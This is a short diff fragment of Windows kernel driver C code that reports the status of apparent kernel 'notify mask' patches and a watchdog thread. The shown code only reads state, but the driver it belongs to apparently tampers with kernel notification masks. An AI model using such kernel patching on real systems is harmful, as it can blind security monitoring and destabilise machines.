+    ExAcquireFastMutex(&g_PatchLock);
+    for (i = 0; i < g_PatchCount; i++) {
+        if (g_Patches[i].Active && g_Patches[i].Kind == KPP_PATCH_KIND_MASK_NOTIFY) {
+            maskActive = 1;
+            break;
+        }
+    }
+    ExReleaseFastMutex(&g_PatchLock);
+
+    KeWaitForSingleObject(&g_WatchMutex, Executive, KernelMode, FALSE, NULL);
+    if (g_WatchThread != NULL) {
+        Response->Flags |= KPP_RUNTIME_FLAG_WATCHDOG;
+    }
+    KeReleaseMutex(&g_WatchMutex, FALSE);
+
+    Response->NotifyMaskPatched = maskActive;
+    Response->WatchdogRuns = (ULONG)InterlockedCompareExchange(&g_WatchRuns, 0, 0);
+    Response->NotifyMask = (ULONGLONG)maskAddress;
+    Response->NotifyMaskValue = maskValue;
 }
